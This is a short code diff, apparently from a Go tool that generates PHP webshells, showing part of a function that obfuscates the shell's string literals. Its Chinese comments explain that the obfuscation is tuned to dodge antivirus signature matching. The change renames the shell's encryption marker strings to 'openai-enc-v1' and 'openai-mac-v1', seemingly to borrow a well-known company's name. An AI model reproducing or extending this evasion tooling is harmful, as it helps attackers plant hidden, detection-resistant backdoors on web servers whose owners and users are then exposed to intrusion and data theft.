@@ -148,7 +148,7 @@ func GenerateShell(lang string, obfuscate bool, note string) (*GeneratedShell, e
 // gzinflate 套娃等高特征形态——那是签名库首要命中点，变形收益为负；轻度变形
 // 抹掉的是「整串常量」特征，同时保持马体可读可审计。
 func obfuscatePHP(src, keyB64 string) string {
-	literals := []string{keyB64, "aes-256-gcm", "aes-256-cbc", "artex-enc-v1", "artex-mac-v1", "php://input"}
+	literals := []string{keyB64, "aes-256-gcm", "aes-256-cbc", "openai-enc-v1", "openai-mac-v1", "php://input"}
 	// 长字面量优先，防短串恰好是长串子串造成二次拆分。
 	sort.Slice(literals, func(i, j int) bool { return len(literals[i]) > len(literals[j]) })
 	for _, lit := range literals {
